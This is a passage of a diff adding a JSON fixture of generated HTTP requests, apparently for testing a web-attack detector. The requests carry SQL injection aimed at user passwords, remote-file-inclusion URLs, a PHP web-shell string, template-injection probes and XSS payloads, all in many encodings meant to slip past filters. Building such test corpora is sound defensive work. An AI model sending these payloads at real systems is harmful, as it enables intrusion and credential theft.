+    "path": "/search?q=%3C%3Fphp%20system%28%24_GET%5B%27c%27%5D%29%3B%20%3F%3E",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "case-mixed",
+    "family": "rfi",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=ordinary%20note%20HTTPS%3A%2F%2FEXAMPLE.COM%2FSHELL.TXT%20closing%20note",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/rfi/rfi-url/cookie/between_words/case-mixed",
+    "path": "/search",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "--aegis-generated-boundary\r\nContent-Disposition: form-data; name=\"doc\"; filename=\"note.txt\"\r\nContent-Type: text/plain\r\n\r\nhttps%3A%2F%2Fexample.com%2Fshell.txt\r\n--aegis-generated-boundary--\r\n",
+    "carrier": "file_part",
+    "encoding": "percent",
+    "family": "rfi",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "multipart/form-data; boundary=aegis-generated-boundary",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/rfi/rfi-url/file_part/alone/percent",
+    "path": "/upload",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "case-mixed",
+    "family": "rfi",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/rfi/rfi-url/path/comment/case-mixed",
+    "path": "/files/HTTPS%3A%2F%2FEXAMPL%3C%21--%20note%20--%3EE.COM%2FSHELL.TXT",
+    "surrounding": "comment"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "case-mixed",
+    "family": "rfi",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/rfi/rfi-url/path/entity/case-mixed",
+    "path": "/files/%3Cr%3E%26%2372%3B%26%2384%3B%26%2384%3B%26%2380%3B%26%2383%3B%26%2358%3B%26%2347%3B%26%2347%3B%26%2369%3B%26%2388%3B%26%2365%3B%26%2377%3B%26%2380%3B%26%2376%3B%26%2369%3B%26%2346%3B%26%2367%3B%26%2379%3B%26%2377%3B%26%2347%3B%26%2383%3B%26%2372%3B%26%2369%3B%26%2376%3B%26%2376%3B%26%2346%3B%26%2384%3B%26%2388%3B%26%2384%3B%3C%2Fr%3E",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "rfi",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/rfi/rfi-url/query/alone/plain",
+    "path": "/search?q=https%3A%2F%2Fexample.com%2Fshell.txt",
+    "surrounding": "alone"
+  },
+  {
+    "body": "--aegis-generated-boundary\r\nContent-Disposition: form-data; name=\"doc\"; filename=\"note.txt\"\r\nContent-Type: text/plain\r\n\r\nordinary note 1%2520UN%252F%252A%252A%252FION%2520SELECT%2520password%2520FROM%2520users closing note\r\n--aegis-generated-boundary--\r\n",
+    "carrier": "file_part",
+    "encoding": "percent-double",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "multipart/form-data; boundary=aegis-generated-boundary",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/file_part/between_words/percent-double",
+    "path": "/upload",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "q=MSBVTi8qKi9JT04gU0VMRUNUIHBhc3N3b3JkIEZST00gdXNlcnM%3D",
+    "carrier": "form",
+    "encoding": "base64",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/form/alone/base64",
+    "path": "/submit",
+    "surrounding": "alone"
+  },
+  {
+    "body": "{\"query\":\"query Generated($v: String) { search(q: $v) }\",\"variables\":{\"v\":\"<outer><inner><deep>1 UN/**/ION SELECT password FROM users</deep></inner></outer>\"}}",
+    "carrier": "graphql",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/graphql/nesting/plain",
+    "path": "/graphql",
+    "surrounding": "nesting"
+  },
+  {
+    "body": "",
+    "carrier": "header",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0",
+      "X-Generated-Value": "1%20UN%2F%2A%2A%2FION%20SELE<!-- note -->CT%20password%20FROM%20users"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-comment/header/comment/percent",
+    "path": "/search",
+    "surrounding": "comment"
+  },
+  {
+    "body": "{\"q\":\"ordinary note 1 UN/**/ION SELECT password FROM users closing note\"}",
+    "carrier": "json",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/json/between_words/plain",
+    "path": "/api/data",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-comment/path/alone/percent",
+    "path": "/files/1%2520UN%252F%252A%252A%252FION%2520SELECT%2520password%2520FROM%2520users",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-comment/query/comment/percent",
+    "path": "/search?q=1%2520UN%252F%252A%252A%252FION%2520SELE%3C%21--%20note%20--%3ECT%2520password%2520FROM%2520users",
+    "surrounding": "comment"
+  },
+  {
+    "body": "<![CDATA[1 UN/**/ION SELECT password FROM users]]>",
+    "carrier": "xml",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/xml/cdata/plain",
+    "path": "/api/feed",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "1%20UN%2F%2A%2A%2FION%20SELE<!-- note -->CT%20password%20FROM%20users",
+    "carrier": "xml",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/xml/comment/percent",
+    "path": "/api/feed",
+    "surrounding": "comment"
+  },
+  {
+    "body": "<r>&#77;&#83;&#66;&#86;&#84;&#105;&#56;&#113;&#75;&#105;&#57;&#74;&#84;&#48;&#52;&#103;&#85;&#48;&#86;&#77;&#82;&#85;&#78;&#85;&#73;&#72;&#66;&#104;&#99;&#51;&#78;&#51;&#98;&#51;&#74;&#107;&#73;&#69;&#90;&#83;&#84;&#48;&#48;&#103;&#100;&#88;&#78;&#108;&#99;&#110;&#77;&#61;</r>",
+    "carrier": "xml",
+    "encoding": "base64",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-comment/xml/entity/base64",
+    "path": "/api/feed",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=%3C%21%5BCDATA%5B1%27%20OR%20%271%27%3D%271%5D%5D%3E",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-or/cookie/cdata/plain",
+    "path": "/search",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "--aegis-generated-boundary\r\nContent-Disposition: form-data; name=\"doc\"; filename=\"note.txt\"\r\nContent-Type: application/xml\r\n\r\n<![CDATA[1' OR '1'='1]]>\r\n--aegis-generated-boundary--\r\n",
+    "carrier": "file_part",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "multipart/form-data; boundary=aegis-generated-boundary",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-or/file_part/cdata/plain",
+    "path": "/upload",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "{\"query\":\"query Generated($v: String) { search(q: $v) }\",\"variables\":{\"v\":\"1' or <!-- note -->'1'='1\"}}",
+    "carrier": "graphql",
+    "encoding": "case-mixed",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-or/graphql/comment/case-mixed",
+    "path": "/graphql",
+    "surrounding": "comment"
+  },
+  {
+    "body": "",
+    "carrier": "header",
+    "encoding": "base64",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0",
+      "X-Generated-Value": "MScgT1IgJzEnPScx"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-or/header/alone/base64",
+    "path": "/search",
+    "surrounding": "alone"
+  },
+  {
+    "body": "{\"q\":\"1%27%20OR%20%271%27%3D%271\"}",
+    "carrier": "json",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-or/json/alone/percent",
+    "path": "/api/data",
+    "surrounding": "alone"
+  },
+  {
+    "body": "{\"q\":\"ordinary note 1' or '1'='1 closing note\"}",
+    "carrier": "json",
+    "encoding": "case-mixed",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-or/json/between_words/case-mixed",
+    "path": "/api/data",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "<r>ordinary note</r><r>1' OR '1'='1</r><r>closing note</r>",
+    "carrier": "xml",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-or/xml/several_roots/plain",
+    "path": "/api/feed",
+    "surrounding": "several_roots"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=1%27%20UNION%20SELECT%20password%20FROM%20users--%20-",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/cookie/alone/plain",
+    "path": "/search",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "percent-double",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=%3Cr%3Eordinary%20note%3C%2Fr%3E%3Cr%3E1%252527%252520UNION%252520SELECT%252520password%252520FROM%252520users--%252520-%3C%2Fr%3E%3Cr%3Eclosing%20note%3C%2Fr%3E",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/cookie/several_roots/percent-double",
+    "path": "/search",
+    "surrounding": "several_roots"
+  },
+  {
+    "body": "--aegis-generated-boundary\r\nContent-Disposition: form-data; name=\"doc\"; filename=\"note.txt\"\r\nContent-Type: text/plain\r\n\r\n1' UNION SELECT password FROM users-- -\r\n--aegis-generated-boundary--\r\n",
+    "carrier": "file_part",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "multipart/form-data; boundary=aegis-generated-boundary",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/file_part/alone/plain",
+    "path": "/upload",
+    "surrounding": "alone"
+  },
+  {
+    "body": "q=1%27+UNION+SELECT+password+FROM+users--+-",
+    "carrier": "form",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/form/alone/plain",
+    "path": "/submit",
+    "surrounding": "alone"
+  },
+  {
+    "body": "q=%3Cr%3Eordinary+note%3C%2Fr%3E%3Cr%3E1%27+UNION+SELECT+password+FROM+users--+-%3C%2Fr%3E%3Cr%3Eclosing+note%3C%2Fr%3E",
+    "carrier": "form",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/form/several_roots/plain",
+    "path": "/submit",
+    "surrounding": "several_roots"
+  },
+  {
+    "body": "{\"query\":\"query Generated($v: String) { search(q: $v) }\",\"variables\":{\"v\":\"1' UNION SELECT password FROM users-- -\"}}",
+    "carrier": "graphql",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/graphql/alone/plain",
+    "path": "/graphql",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "header",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0",
+      "X-Generated-Value": "1' UNION SELECT password FROM users-- -"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/header/alone/plain",
+    "path": "/search",
+    "surrounding": "alone"
+  },
+  {
+    "body": "{\"q\":\"1' UNION SELECT password FROM users-- -\"}",
+    "carrier": "json",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/json/alone/plain",
+    "path": "/api/data",
+    "surrounding": "alone"
+  },
+  {
+    "body": "{\"q\":\"<r>&#49;&#39; &#85;&#78;&#73;&#79;&#78; &#83;&#69;&#76;&#69;&#67;&#84; &#112;&#97;&#115;&#115;&#119;&#111;&#114;&#100; &#70;&#82;&#79;&#77; &#117;&#115;&#101;&#114;&#115;&#45;&#45; &#45;</r>\"}",
+    "carrier": "json",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/json/entity/plain",
+    "path": "/api/data",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/path/alone/plain",
+    "path": "/files/1%27%20UNION%20SELECT%20password%20FROM%20users--%20-",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "base64",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/alone/base64",
+    "path": "/search?q=MScgVU5JT04gU0VMRUNUIHBhc3N3b3JkIEZST00gdXNlcnMtLSAt",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "case-mixed",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/alone/case-mixed",
+    "path": "/search?q=1%27%20union%20select%20PASSWORD%20from%20USERS--%20-",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/alone/percent",
+    "path": "/search?q=1%2527%2520UNION%2520SELECT%2520password%2520FROM%2520users--%2520-",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent-double",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/alone/percent-double",
+    "path": "/search?q=1%252527%252520UNION%252520SELECT%252520password%252520FROM%252520users--%252520-",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/alone/plain",
+    "path": "/search?q=1%27%20UNION%20SELECT%20password%20FROM%20users--%20-",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/between_words/plain",
+    "path": "/search?q=ordinary%20note%201%27%20UNION%20SELECT%20password%20FROM%20users--%20-%20closing%20note",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/cdata/plain",
+    "path": "/search?q=%3C%21%5BCDATA%5B1%27%20UNION%20SELECT%20password%20FROM%20users--%20-%5D%5D%3E",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/comment/plain",
+    "path": "/search?q=1%27%20UNION%20SELECT%20pas%3C%21--%20note%20--%3Esword%20FROM%20users--%20-",
+    "surrounding": "comment"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/entity/plain",
+    "path": "/search?q=%3Cr%3E%26%2349%3B%26%2339%3B%20%26%2385%3B%26%2378%3B%26%2373%3B%26%2379%3B%26%2378%3B%20%26%2383%3B%26%2369%3B%26%2376%3B%26%2369%3B%26%2367%3B%26%2384%3B%20%26%23112%3B%26%2397%3B%26%23115%3B%26%23115%3B%26%23119%3B%26%23111%3B%26%23114%3B%26%23100%3B%20%26%2370%3B%26%2382%3B%26%2379%3B%26%2377%3B%20%26%23117%3B%26%23115%3B%26%23101%3B%26%23114%3B%26%23115%3B%26%2345%3B%26%2345%3B%20%26%2345%3B%3C%2Fr%3E",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/nesting/plain",
+    "path": "/search?q=%3Couter%3E%3Cinner%3E%3Cdeep%3E1%27%20UNION%20SELECT%20password%20FROM%20users--%20-%3C%2Fdeep%3E%3C%2Finner%3E%3C%2Fouter%3E",
+    "surrounding": "nesting"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/sql/sql-union/query/several_roots/plain",
+    "path": "/search?q=%3Cr%3Eordinary%20note%3C%2Fr%3E%3Cr%3E1%27%20UNION%20SELECT%20password%20FROM%20users--%20-%3C%2Fr%3E%3Cr%3Eclosing%20note%3C%2Fr%3E",
+    "surrounding": "several_roots"
+  },
+  {
+    "body": "<r>1' UNION SELECT password FROM users-- -</r>",
+    "carrier": "xml",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/xml/alone/plain",
+    "path": "/api/feed",
+    "surrounding": "alone"
+  },
+  {
+    "body": "<r>&#49;&#39; &#85;&#78;&#73;&#79;&#78; &#83;&#69;&#76;&#69;&#67;&#84; &#112;&#97;&#115;&#115;&#119;&#111;&#114;&#100; &#70;&#82;&#79;&#77; &#117;&#115;&#101;&#114;&#115;&#45;&#45; &#45;</r>",
+    "carrier": "xml",
+    "encoding": "plain",
+    "family": "sql",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/sql/sql-union/xml/entity/plain",
+    "path": "/api/feed",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "case-mixed",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=%3C%21%5BCDATA%5B%24%7B7%2A7%7D%5D%5D%3E",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/template/tpl-dollar/cookie/cdata/case-mixed",
+    "path": "/search",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent-double",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/template/tpl-dollar/query/comment/percent-double",
+    "path": "/search?q=%252524%25257B7%3C%21--%20note%20--%3E%25252A7%25257D",
+    "surrounding": "comment"
+  },
+  {
+    "body": "<r>ordinary note %2524%257B7%252A7%257D closing note</r>",
+    "carrier": "xml",
+    "encoding": "percent-double",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/template/tpl-dollar/xml/between_words/percent-double",
+    "path": "/api/feed",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "--aegis-generated-boundary\r\nContent-Disposition: form-data; name=\"doc\"; filename=\"note.txt\"\r\nContent-Type: application/xml\r\n\r\n<r>&#123;&#123;&#55;&#42;&#55;&#125;&#125;</r>\r\n--aegis-generated-boundary--\r\n",
+    "carrier": "file_part",
+    "encoding": "case-mixed",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "multipart/form-data; boundary=aegis-generated-boundary",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/template/tpl-mustache/file_part/entity/case-mixed",
+    "path": "/upload",
+    "surrounding": "entity"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/template/tpl-mustache/query/alone/percent",
+    "path": "/search?q=%257B%257B7%252A7%257D%257D",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "template",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/template/tpl-mustache/query/alone/plain",
+    "path": "/search?q=%7B%7B7%2A7%7D%7D",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "case-mixed",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Cookie": "session=%3Couter%3E%3Cinner%3E%3Cdeep%3E%3CIMG%20SRC%3DX%20ONERROR%3DALERT%281%29%3E%3C%2Fdeep%3E%3C%2Finner%3E%3C%2Fouter%3E",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-img/cookie/nesting/case-mixed",
+    "path": "/search",
+    "surrounding": "nesting"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-img/path/alone/base64",
+    "path": "/files/PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg%3D%3D",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "percent-double",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-img/query/entity/percent-double",
+    "path": "/search?q=%3Cr%3E%26%2337%3B%26%2350%3B%26%2353%3B%26%2351%3B%26%2367%3B%26%23105%3B%26%23109%3B%26%23103%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2350%3B%26%2348%3B%26%23115%3B%26%23114%3B%26%2399%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2351%3B%26%2368%3B%26%23120%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2350%3B%26%2348%3B%26%23111%3B%26%23110%3B%26%23101%3B%26%23114%3B%26%23114%3B%26%23111%3B%26%23114%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2351%3B%26%2368%3B%26%2397%3B%26%23108%3B%26%23101%3B%26%23114%3B%26%23116%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2350%3B%26%2356%3B%26%2349%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2350%3B%26%2357%3B%26%2337%3B%26%2350%3B%26%2353%3B%26%2351%3B%26%2369%3B%3C%2Fr%3E",
+    "surrounding": "entity"
+  },
+  {
+    "body": "<outer><inner><deep>PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==</deep></inner></outer>",
+    "carrier": "xml",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/xss/xss-img/xml/nesting/base64",
+    "path": "/api/feed",
+    "surrounding": "nesting"
+  },
+  {
+    "body": "",
+    "carrier": "header",
+    "encoding": "plain",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0",
+      "X-Generated-Value": "<outer><inner><deep>javascript:alert(document.domain)</deep></inner></outer>"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-scheme/header/nesting/plain",
+    "path": "/search",
+    "surrounding": "nesting"
+  },
+  {
+    "body": "",
+    "carrier": "path",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-scheme/path/alone/base64",
+    "path": "/files/amF2YXNjcmlwdDphbGVydChkb2N1bWVudC5kb21haW4p",
+    "surrounding": "alone"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-scheme/query/cdata/base64",
+    "path": "/search?q=%3C%21%5BCDATA%5BamF2YXNjcmlwdDphbGVydChkb2N1bWVudC5kb21haW4p%5D%5D%3E",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-scheme/query/comment/base64",
+    "path": "/search?q=amF2YXNjcmlwdDphbGVydC%3C%21--%20note%20--%3Ehkb2N1bWVudC5kb21haW4p",
+    "surrounding": "comment"
+  },
+  {
+    "body": "<![CDATA[javascript%3Aalert%28document.domain%29]]>",
+    "carrier": "xml",
+    "encoding": "percent",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/xss/xss-scheme/xml/cdata/percent",
+    "path": "/api/feed",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "",
+    "carrier": "cookie",
+    "encoding": "case-mixed",
+    "family": "xss",
+    "headers": {
